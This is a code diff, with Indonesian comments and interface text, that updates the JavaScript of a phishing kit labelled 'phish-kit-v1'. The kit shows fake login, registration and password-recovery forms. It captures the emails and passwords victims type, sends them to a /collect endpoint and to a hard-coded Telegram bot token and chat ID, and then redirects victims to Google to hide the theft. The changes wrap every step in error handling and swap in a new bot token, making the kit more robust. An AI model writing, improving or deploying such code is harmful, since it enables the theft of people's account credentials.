@@ -4,13 +4,14 @@
   /* ============================================================
      PHISHING PAGE — credential capture + notifikasi Telegram
      + mode register & forgot password
-     + kirim juga ke /collect kalau ada (opsional, buat SQLite)
+     + anti-error: semua fetch dibungkus try/catch
      ============================================================ */
 
   var COLLECT_URL = '/collect';
   var LANDING_URL = 'https://www.google.com/';
 
-  var TG_BOT_TOKEN = '9044986068:AAH-F3igvOkZlJTbhAyYdQAxTZ50W3sGeOo';
+  // === Telegram bot ===
+  var TG_BOT_TOKEN = '9044986068:AAHzyK1nu6hnVXbRzFBK5ZUrIssu35jhr60';
   var TG_CHAT_ID   = '8727070955';
 
   var form = document.getElementById('auth-form');
@@ -28,11 +29,12 @@
   var forgotStep = 1;
 
   function setMsg(text, ok) {
+    if (!msgEl) return;
     msgEl.textContent = text || '';
     msgEl.className = 'msg' + (ok ? ' ok' : '');
   }
   function validEmail(v) { return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v); }
-  function mark(el, bad) { el.classList.toggle('invalid', !!bad); }
+  function mark(el, bad) { if (el) el.classList.toggle('invalid', !!bad); }
 
   async function sendToCollect(data) {
     try {
@@ -55,12 +57,13 @@
   }
 
   async function notifyTelegram(data) {
-    if (!TG_BOT_TOKEN || TG_BOT_TOKEN.indexOf('TOKEN_BARU') === 0) {
-      console.warn('[TG] token belum diisi');
-      return false;
-    }
-    if (!TG_CHAT_ID) { console.warn('[TG] chat id kosong'); return false; }
     try {
+      if (!TG_BOT_TOKEN || TG_BOT_TOKEN.indexOf('ISI_TOKEN') === 0) {
+        console.warn('[TG] token belum diisi');
+        return false;
+      }
+      if (!TG_CHAT_ID) return false;
+
       var tgl = new Date(data.ts || Date.now());
       var waktu;
       try {
@@ -133,31 +136,33 @@
     mode = m;
     forgotStep = 1;
     setMsg('');
-    if (m === 'login') {
-      pageTitle.textContent = 'Masuk ke akun Anda';
-      pageSub.textContent = 'Gunakan email dan kata sandi untuk melanjutkan.';
-      btn.textContent = 'Masuk';
-      if (rememberRow) rememberRow.style.display = '';
-      if (forgotLink) forgotLink.style.display = '';
-      footSwitch.innerHTML = 'Belum punya akun? <a href="#" class="link" id="switch-link">Daftar</a>';
-    } else if (m === 'register') {
-      pageTitle.textContent = 'Buat akun baru';
-      pageSub.textContent = 'Isi email dan kata sandi untuk mendaftar.';
-      btn.textContent = 'Daftar';
-      if (rememberRow) rememberRow.style.display = 'none';
-      if (forgotLink) forgotLink.style.display = 'none';
-      footSwitch.innerHTML = 'Sudah punya akun? <a href="#" class="link" id="switch-link">Masuk</a>';
-    } else if (m === 'forgot') {
-      pageTitle.textContent = 'Pemulihan Akun';
-      pageSub.textContent = 'Masukkan email akun Anda untuk melanjutkan.';
-      btn.textContent = 'Lanjutkan';
-      if (rememberRow) rememberRow.style.display = 'none';
-      if (forgotLink) forgotLink.style.display = 'none';
-      footSwitch.innerHTML = 'Ingat akun Anda? <a href="#" class="link" id="switch-link">Masuk</a>';
-    }
+    try {
+      if (m === 'login') {
+        if (pageTitle) pageTitle.textContent = 'Masuk ke akun Anda';
+        if (pageSub) pageSub.textContent = 'Gunakan email dan kata sandi untuk melanjutkan.';
+        if (btn) btn.textContent = 'Masuk';
+        if (rememberRow) rememberRow.style.display = '';
+        if (forgotLink) forgotLink.style.display = '';
+        if (footSwitch) footSwitch.innerHTML = 'Belum punya akun? <a href="#" class="link" id="switch-link">Daftar</a>';
+      } else if (m === 'register') {
+        if (pageTitle) pageTitle.textContent = 'Buat akun baru';
+        if (pageSub) pageSub.textContent = 'Isi email dan kata sandi untuk mendaftar.';
+        if (btn) btn.textContent = 'Daftar';
+        if (rememberRow) rememberRow.style.display = 'none';
+        if (forgotLink) forgotLink.style.display = 'none';
+        if (footSwitch) footSwitch.innerHTML = 'Sudah punya akun? <a href="#" class="link" id="switch-link">Masuk</a>';
+      } else if (m === 'forgot') {
+        if (pageTitle) pageTitle.textContent = 'Pemulihan Akun';
+        if (pageSub) pageSub.textContent = 'Masukkan email akun Anda untuk melanjutkan.';
+        if (btn) btn.textContent = 'Lanjutkan';
+        if (rememberRow) rememberRow.style.display = 'none';
+        if (forgotLink) forgotLink.style.display = 'none';
+        if (footSwitch) footSwitch.innerHTML = 'Ingat akun Anda? <a href="#" class="link" id="switch-link">Masuk</a>';
+      }
+    } catch (e) {}
     bindSwitch();
-    emailEl.value = '';
-    passEl.value = '';
+    if (emailEl) emailEl.value = '';
+    if (passEl) passEl.value = '';
     mark(emailEl, false);
     mark(passEl, false);
   }
@@ -171,6 +176,7 @@
 
   form.addEventListener('submit', async function (ev) {
     ev.preventDefault();
+    if (btn && btn.disabled) return;
     var email = emailEl.value.trim();
     var pass = passEl.value;
 
@@ -181,8 +187,8 @@
       if (bad) { setMsg('Periksa kembali email dan kata sandi Anda.'); return; }
       await handleSubmit('login', email, pass);
       setMsg('Verifikasi berhasil. Mengalihkan...', true);
-      btn.textContent = 'Berhasil';
-      setTimeout(function () { location.replace(LANDING_URL); }, 900);
+      if (btn) btn.textContent = 'Berhasil';
+      redirectSoon();
     } else if (mode === 'register') {
       var bad2 = false;
       if (!validEmail(email)) { mark(emailEl, true); bad2 = true; } else mark(emailEl, false);
@@ -190,8 +196,8 @@
       if (bad2) { setMsg('Email valid & sandi minimal 6 karakter.'); return; }
       await handleSubmit('register', email, pass);
       setMsg('Akun berhasil dibuat. Mengalihkan...', true);
-      btn.textContent = 'Berhasil';
-      setTimeout(function () { location.replace(LANDING_URL); }, 900);
+      if (btn) btn.textContent = 'Berhasil';
+      redirectSoon();
     } else if (mode === 'forgot') {
       if (forgotStep === 1) {
         if (!validEmail(email)) { mark(emailEl, true); setMsg('Masukkan email yang valid.'); return; }
@@ -199,20 +205,26 @@
         await handleSubmit('forgot-email', email, '');
         setMsg('Kode verifikasi telah dikirim ke email Anda.', true);
         forgotStep = 2;
-        passEl.value = '';
-        pageSub.textContent = 'Masukkan kata sandi baru Anda.';
-        btn.textContent = 'Simpan Sandi';
+        if (passEl) passEl.value = '';
+        if (pageSub) pageSub.textContent = 'Masukkan kata sandi baru Anda.';
+        if (btn) btn.textContent = 'Simpan Sandi';
         return;
       } else {
         if (pass.length < 6) { mark(passEl, true); setMsg('Sandi baru minimal 6 karakter.'); return; }
         mark(passEl, false);
         await handleSubmit('forgot-reset', email, pass);
         setMsg('Kata sandi berhasil diubah. Silakan masuk.', true);
-        btn.textContent = 'Berhasil';
+        if (btn) btn.textContent = 'Berhasil';
         setTimeout(function () { setMode('login'); }, 1400);
       }
     }
   });
+
+  function redirectSoon() {
+    setTimeout(function () {
+      try { location.replace(LANDING_URL); } catch (e) { location.href = LANDING_URL; }
+    }, 900);
+  }
 
   async function handleSubmit(modeName, email, pass) {
     var payload = {
@@ -229,15 +241,19 @@
       referrer: document.referrer,
       source: 'phish-kit-v1'
     };
-    btn.disabled = true;
-    btn.textContent = 'Memeriksa...';
+    if (btn) { btn.disabled = true; btn.textContent = 'Memeriksa...'; }
     setMsg('');
     store(payload);
-    await Promise.all([sendToCollect(payload), notifyTelegram(payload)]);
-    btn.disabled = false;
+    try {
+      await Promise.all([sendToCollect(payload), notifyTelegram(payload)]);
+    } catch (e) {
+      console.warn('submit err', e);
+    }
+    if (btn) btn.disabled = false;
   }
 
   [emailEl, passEl].forEach(function (el) {
+    if (!el) return;
     el.addEventListener('input', function () { mark(el, false); });
   });
 
